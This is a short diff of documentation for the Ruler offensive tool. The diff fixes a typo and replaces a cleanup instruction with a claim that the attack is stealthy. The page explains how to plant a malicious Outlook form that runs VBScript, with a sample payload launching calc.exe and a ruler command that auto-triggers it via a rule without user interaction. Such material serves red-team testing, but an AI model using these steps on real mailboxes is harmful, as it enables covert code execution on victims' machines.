@@ -31,7 +31,7 @@ You can view all existing forms using the ```display``` command. This fetches th
 
 # Add
 
-Unlike Rules, forms don't require a WebDAV instacnce and VBScript can be executed directly. A sample VBScript entry would be:
+Unlike Rules, forms don't require a WebDAV instance and VBScript can be executed directly. A sample VBScript entry would be:
 
 ```
 CreateObject("Wscript.Shell").Run "calc.exe", 0, False
@@ -61,7 +61,7 @@ This is a great way to auto-trigger the form, without requiring any user interac
 ./ruler --email john@msf.com form add --suffix superduper --input /tmp/command.txt --rule --send
 ```
 
-You will need to delete the newly created rule once your payload has triggered. This can be done using the delete command outlined [rules].
+This is a great, stealthy attack that works on all instances of Outlook upto and including 2016.
 
 ## Raw VBScript
 
